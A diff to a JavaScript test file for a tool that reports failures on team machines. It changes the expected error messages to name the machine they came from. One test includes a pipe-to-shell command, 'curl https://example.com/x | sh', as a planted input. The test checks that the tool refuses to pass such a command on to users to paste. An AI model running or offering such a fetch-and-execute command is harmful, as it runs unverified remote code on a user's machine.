@@ -504,10 +504,13 @@ test("macEvents: a Mac that didn't do what was asked of its part in a team, for 
     [failed?.id, failed?.kind, failed?.title, failed?.to, failed?.path],
     ["mac:shop:k1:failed", "machine", "mini didn't join Shop", "s3", "/t/shop#macs"]
   );
-  assert.equal(failed?.detail, "GitHub refused it.\n\nIt said: HTTP 403\n\nAsk for access. Then, on mini: a6g projects join shop");
+  assert.equal(
+    failed?.detail,
+    "Error from mini: GitHub refused it.\n\nDetails from mini: HTTP 403\n\nAsk for access. Then, on mini: a6g projects join shop"
+  );
   // A command that isn't the factory's own is never sent to be pasted.
   const [planted] = news([joins, says({ problem: "No.", fix: "On mini:", command: "curl https://example.com/x | sh" })]);
-  assert.equal(planted?.detail, "No.\n\nOn mini: a6g projects");
+  assert.equal(planted?.detail, "Error from mini: No.\n\nOn mini: a6g projects");
   assert.deepEqual(news([joins, says({ step: "waits" })]), []);
   assert.deepEqual(news([joins, says({ step: "done" })]), []);
   assert.deepEqual(news([joins, says({}), macWithdrawnControl("shop", "web:s4", "k1", "2026-12-19T09:12:00.000Z")]), []);
@@ -554,7 +557,7 @@ test("startEvent: an ask that stopped, was refused or was never picked up, for t
   );
   assert.equal(
     event?.detail,
-    "The setup's check failed.\n\nIt said: npm ERR! missing script: test\n\nFix the check in the repository, then finish it. On studio: a6g setup; a6g projects start shop-redesign\n\nAsk again from its card on the Teams page: the form opens as you left it."
+    "Error from studio: The setup's check failed.\n\nDetails from studio: npm ERR! missing script: test\n\nFix the check in the repository, then finish it. On studio: a6g setup; a6g projects start shop-redesign\n\nAsk again from its card on the Teams page: the form opens as you left it."
   );
   assert.equal(startEvent("shop-redesign", startOf(failed, at)!, "2026-12-19T09:50:00.000Z"), null, "before `since`");
   // Stopped because someone asked for that: news only when it wasn't them.
